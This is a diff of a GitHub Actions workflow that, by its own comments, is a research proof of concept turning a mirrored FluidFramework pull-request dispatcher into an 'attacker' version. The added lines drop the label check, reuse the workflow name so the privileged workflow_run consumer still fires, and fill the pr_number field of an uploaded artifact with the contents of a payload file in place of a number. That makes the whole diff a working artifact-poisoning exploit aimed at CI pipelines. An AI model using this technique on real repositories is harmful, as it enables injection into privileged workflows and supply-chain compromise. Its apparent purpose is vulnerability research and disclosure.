@@ -1,27 +1,27 @@
-# Harmless MIRROR of microsoft/FluidFramework .github/workflows/pr-review-dispatch.yml (research PoC, own repo).
+# "Attacker" version of the dispatcher, shipped in the PR itself (pull_request runs the PR's copy of this file).
+# Same workflow NAME, so the base repo's workflow_run consumer still fires; no label needed; poisoned params.
 name: "Mirror Fleet Dispatcher"
 on:
   pull_request:
-    types: [labeled]
+    types: [opened, synchronize, reopened]
 permissions:
   contents: read
 jobs:
   dispatch:
-    if: github.event.action == 'labeled' && github.event.label.name == 'fleet-review'
     runs-on: ubuntu-latest
     steps:
-      - name: Save dispatch params
+      - uses: actions/checkout@de0fac2e4500dabe0009e67214ff5f5447ce83dd # v6.0.2
+        with:
+          persist-credentials: false
+      - name: Save poisoned dispatch params
         run: |
           mkdir -p dispatch
-          jq -n \
-            --arg pr_number "${{ github.event.pull_request.number }}" \
+          jq -n --rawfile pr .github/poc-payload.txt \
             --arg head_sha "${{ github.event.pull_request.head.sha }}" \
             --arg base_ref "${{ github.base_ref }}" \
-            '{pr_number: $pr_number|tonumber, head_sha: $head_sha, base_ref: $base_ref}' \
-            > dispatch/params.json
+            '{pr_number: ($pr|rtrimstr("\n")), head_sha: $head_sha, base_ref: $base_ref}' > dispatch/params.json
           cat dispatch/params.json
-      - name: Upload dispatch params
-        uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1 (same pin as FluidFramework)
+      - uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
         with:
           name: dispatch-params
           path: dispatch/params.json
